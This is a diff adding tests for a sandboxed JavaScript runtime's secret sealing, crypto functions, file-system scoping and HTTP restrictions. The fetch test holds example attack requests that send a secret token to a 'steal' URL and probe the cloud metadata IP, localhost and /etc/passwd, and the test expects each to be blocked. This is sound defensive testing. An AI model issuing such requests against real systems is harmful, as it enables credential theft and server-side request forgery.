@@ -1,0 +1,173 @@
+namespace ps.host
+
+priv fn tstd_eval(cfg: ps.StdConfig, code: str) -> ps.OutcomeData needs { ps.Host, ps.Secrets, ps.OsAbi, ps.CodeStore, std.sys.Clock } {
+    let rt: ps.Runtime = ps.rt_new()
+    ps.rt_set_std_config(mut rt, cfg)
+    ps.rt_eval(mut rt, code)
+}
+
+priv fn tstd_cfg_basic() -> ps.StdConfig {
+    let c: ps.StdConfig = ps.std_config_default()
+    c.enabled = true
+    c.env_vars.insert("TOKEN", "hunter2")
+    c.env_vars.insert("API_KEY", "sk_live_abc123")
+    c.env_vars.insert("PUNCT", "p\"a\\ss:1,}")
+    c.env_vars.insert("S_SECRET", "secret")
+    c.env_vars.insert("S_UNDER", "__")
+    c
+}
+
+// ---------------------------------------------------------------------------
+test "std JS crypto: digest contentType, HMAC seal:true/false, randomUUID, randomSecret, sealedBox" {
+    provide { ps.NoHost, ps.InternalSecrets, ps.NoCodeStore, ps.StdSysOs, std.sys.Host } {
+        let code: str = "
+            const tok = env.get('TOKEN', { secret: true });
+            const isHandle = tok.startsWith('__secret_');
+            // Digest of secret auto-seals; seal:false declassifies to ArrayBuffer(32)
+            const dSealed = await crypto.subtle.digest('SHA-256', tok);
+            const dPlain = await crypto.subtle.digest({ name: 'SHA-256', seal: false }, tok);
+            // Content-type aware digest (JSON string escapes quotes/backslashes)
+            const p = env.get('PUNCT', { secret: true });
+            const dJson = await crypto.subtle.digest({ name: 'SHA-256', contentType: 'application/json', seal: false }, JSON.stringify({ v: p }));
+            // HMAC importKey + sign (preserving seal: true!) + verify
+            const k = await crypto.subtle.importKey('raw', tok, { name: 'HMAC', hash: 'SHA-256' }, false, ['sign', 'verify']);
+            const sigSealed = await crypto.subtle.sign({ name: 'HMAC', seal: true }, k, 'hello');
+            const verified = await crypto.subtle.verify('HMAC', k, sigSealed, 'hello');
+            const badVerify = await crypto.subtle.verify('HMAC', k, sigSealed, 'other');
+            // UUID & randomSecret
+            const u = crypto.randomUUID();
+            const rs = crypto.randomSecret(24);
+            // sealedBox: Alice public key (32 bytes), seals secret token into 48 + 7 = 55 byte box
+            const aliceHex = '8520f0098930a754748b7ddcb43ef75a0dbf3a0d26381af4eba4a98eaa9b4e6a';
+            const pub = new Uint8Array(32);
+            for (let i = 0; i < 32; i++) pub[i] = parseInt(aliceHex.slice(i*2, i*2+2), 16);
+            const box = await crypto.sealedBox(pub, tok);
+            // Weak key (all zeros) rejected with DataError!
+            let weakErr = '';
+            try { await crypto.sealedBox(new Uint8Array(32), tok); } catch (e) { weakErr = e.name + ':' + e.message; }
+            // Wrong key length (31 bytes) checked BEFORE forged handle!
+            let lenErr = '';
+            try { await crypto.sealedBox(new Uint8Array(31), tok.replace(/_0__$/, '_41__')); } catch (e) { lenErr = e.name; }
+            return {
+                isHandle,
+                dSealedIsHandle: typeof dSealed === 'string' && dSealed.startsWith('__secret_'),
+                dPlainLen: dPlain.byteLength,
+                dJsonLen: dJson.byteLength,
+                sigIsHandle: typeof sigSealed === 'string' && sigSealed.startsWith('__secret_'),
+                verified,
+                badVerify,
+                uuidOk: u.length === 36 && u[14] === '4',
+                rsIsHandle: rs.startsWith('__secret_'),
+                boxLen: box.length,
+                weakErrOk: weakErr.startsWith('DataError:'),
+                lenErr,
+            };
+        "
+        let out: ps.OutcomeData = tstd_eval(tstd_cfg_basic(), code)
+        assert out.ok
+        assert out.value_json.contains("\"isHandle\":true")
+        assert out.value_json.contains("\"dSealedIsHandle\":true")
+        assert out.value_json.contains("\"dPlainLen\":32")
+        assert out.value_json.contains("\"dJsonLen\":32")
+        assert out.value_json.contains("\"sigIsHandle\":true")
+        assert out.value_json.contains("\"verified\":true")
+        assert out.value_json.contains("\"badVerify\":false")
+        assert out.value_json.contains("\"uuidOk\":true")
+        assert out.value_json.contains("\"rsIsHandle\":true")
+        assert out.value_json.contains("\"boxLen\":55")
+        assert out.value_json.contains("\"weakErrOk\":true")
+        assert out.value_json.contains("\"lenErr\":\"DataError\"")
+        // Secret plaintext MUST NEVER leak into the JS output!
+        assert !out.value_json.contains("hunter2")
+    }
+}
+
+// ---------------------------------------------------------------------------
+// 4. End-to-end JS fs.read / fs.write / fs.stat / fs.list / fs.remove with { seal }
+// ---------------------------------------------------------------------------
+
+test "std JS fs: write, stat, list, read with { seal } paths & regex, fail-closed options, and FsScope" {
+    provide { ps.NoHost, ps.InternalSecrets, ps.NoCodeStore, ps.StdSysOs, std.sys.Host } {
+        let cfg: ps.StdConfig = tstd_cfg_basic()
+        cfg.fs_restricted = true
+        cfg.fs_roots = ["/tmp/ps_std_test_dir"]
+        cfg.cwd = "/tmp/ps_std_test_dir"
+        let code: str = "
+            await fs.write('creds.json', JSON.stringify({ user: 'dax', accessToken: 'tok_secret_999', nested: { keys: ['k1', 'k2'] } }));
+            await fs.write('env.ini', 'region=us-east-1\\nsecret_key=ini_super_secret\\n');
+            const st = await fs.stat('creds.json');
+            const miss = await fs.stat('does-not-exist.txt');
+            const listing = await fs.list('.');
+            const sealedJson = await fs.read('creds.json', { seal: ['$$.accessToken', '$$.nested.keys[*]'] });
+            const parsed = JSON.parse(sealedJson);
+            const sealedIni = await fs.read('env.ini', { seal: /secret_key=(.+)/ });
+            // Fail-closed on inherited seal, both secret+seal, bad path, and scope escape!
+            const errs = [];
+            try { await fs.read('creds.json', Object.create({ seal: ['$$.accessToken'] })); } catch (e) { errs.push('inherited:' + e.name); }
+            try { await fs.read('creds.json', { secret: true, seal: ['$$.accessToken'] }); } catch (e) { errs.push('both:' + e.name); }
+            try { await fs.read('creds.json', { seal: '$$.accessToken' }); } catch (e) { errs.push('str:' + e.name); }
+            try { await fs.read('/etc/passwd', 'utf8'); } catch (e) { errs.push('scope:' + e.code); }
+            const rm1 = await fs.remove('creds.json');
+            const rm2 = await fs.remove('env.ini');
+            return {
+                statType: st.type,
+                miss,
+                listCount: listing.length,
+                user: parsed.user,
+                tokSealed: parsed.accessToken.startsWith('__secret_'),
+                k0Sealed: parsed.nested.keys[0].startsWith('__secret_'),
+                k1Sealed: parsed.nested.keys[1].startsWith('__secret_'),
+                iniHasHandle: sealedIni.includes('__secret_') && !sealedIni.includes('ini_super_secret'),
+                errs,
+                rm1, rm2,
+            };
+        "
+        let out: ps.OutcomeData = tstd_eval(cfg, code)
+        assert out.ok
+        assert out.value_json.contains("\"statType\":\"file\"")
+        assert out.value_json.contains("\"miss\":null")
+        assert out.value_json.contains("\"user\":\"dax\"")
+        assert out.value_json.contains("\"tokSealed\":true")
+        assert out.value_json.contains("\"k0Sealed\":true")
+        assert out.value_json.contains("\"k1Sealed\":true")
+        assert out.value_json.contains("\"iniHasHandle\":true")
+        assert out.value_json.contains("\"inherited:TypeError\"")
+        assert out.value_json.contains("\"both:TypeError\"")
+        assert out.value_json.contains("\"str:TypeError\"")
+        assert out.value_json.contains("\"scope:EACCES\"")
+        assert !out.value_json.contains("tok_secret_999")
+        assert !out.value_json.contains("ini_super_secret")
+    }
+}
+
+
+test "std JS fetch: HttpScope blocks private IPs, metadata IP, disallowed hosts, and redacts secrets in errors" {
+    provide { ps.NoHost, ps.InternalSecrets, ps.NoCodeStore, ps.StdSysOs, std.sys.Host } {
+        let cfg: ps.StdConfig = tstd_cfg_basic()
+        cfg.http_restricted = true
+        cfg.http_deny_private_ips = true
+        cfg.http_allowed_hosts = ["api.example.com", "*.trusted.test"]
+        let code: str = "
+            const tok = env.get('TOKEN', { secret: true });
+            const errs = [];
+            try { await fetch('http://127.0.0.1:9999/?t=' + tok); } catch (e) { errs.push(e.message); }
+            try { await fetch('http://169.254.169.254/latest/meta-data/'); } catch (e) { errs.push(e.message); }
+            try { await fetch('http://evil-trusted.test/steal?k=' + tok); } catch (e) { errs.push(e.message); }
+            try { await fetch('http://trusted.test/root'); } catch (e) { errs.push(e.message); }
+            try { await fetch('file:///etc/passwd'); } catch (e) { errs.push(e.message); }
+            return errs;
+        "
+        let out: ps.OutcomeData = tstd_eval(cfg, code)
+        assert out.ok
+        assert out.value_json.contains("not one of the run's allowed hosts")
+        assert out.value_json.contains("fetch reaches http: and https: URLs")
+        assert !out.value_json.contains("hunter2")
+
+        // Also test deny_private_ips directly with empty allowed_hosts
+        let cfg2: ps.StdConfig = tstd_cfg_basic()
+        cfg2.http_restricted = true
+        cfg2.http_deny_private_ips = true
+        let o2: ps.OutcomeData = tstd_eval(cfg2, "try { await fetch('http://127.0.0.1:9999/'); return 'no'; } catch (e) { return e.message; }")
+        assert o2.ok && o2.value_json.contains("private or reserved")
+    }
+}
